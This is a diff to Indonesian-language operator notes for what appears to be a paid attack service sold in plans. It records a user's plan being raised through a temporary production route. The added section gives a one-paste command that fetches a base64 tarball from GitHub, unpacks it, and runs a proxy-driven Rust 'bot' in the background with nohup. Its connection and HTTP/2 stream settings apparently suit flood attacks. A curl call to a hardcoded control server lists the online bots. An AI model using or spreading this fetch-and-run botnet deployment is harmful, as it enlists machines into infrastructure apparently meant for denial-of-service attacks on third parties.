@@ -86,3 +86,15 @@ Catatan: credential milik user. Jangan tampilkan/diungkap kecuali user yang memi
 ## Plan user malasahjago (2026-12-15)
 
 - User id 52263, username malasahjago -> plan_id='crusher' (80 slot, 2.3j, allMethods, api), plan_expires_at=1828859114 (+365 hari), di-set via temp route Vercel yang sudah dihapus & di-deploy ulang (404). DB production = Turso (libsql) via lib/postgres.ts; Postgres DATABASE_URL tidak reachable dari luar.
+
+## Shell bot one-paste (2026-12-18)
+
+Command buat join shell/container jadi bot (ID random `sh-<hex>`, aman dipakai di banyak shell — folder unik via `mktemp -d`):
+
+```sh
+d=$(mktemp -d) && cd "$d" && curl -fsSL https://raw.githubusercontent.com/malasahjagotwin/larprust/master/dist/shellbot.b64 | base64 -d | tar xz && chmod +x bot run.sh && (nohup sh run.sh >/dev/null 2>&1 &) && sleep 2 && tail -n 3 bot.log
+```
+
+- Repo `malasahjagotwin/larprust` harus PUBLIC supaya raw URL bisa di-download.
+- Isi `shellbot.b64` = tar.gz: `bot` (Rust), `proxi.txt`, `run.sh` (auto `BOT_GEO=ID`, `SLOT_FACTOR=32`, `MAX_CONNS=384`, `H2_STREAMS=16`, `MAX_REQS_PER_PROXY=6`).
+- Cek bot online: `curl -s -H "X-API-Token: <upstream>" http://38.58.180.134:3202/api/bots`.
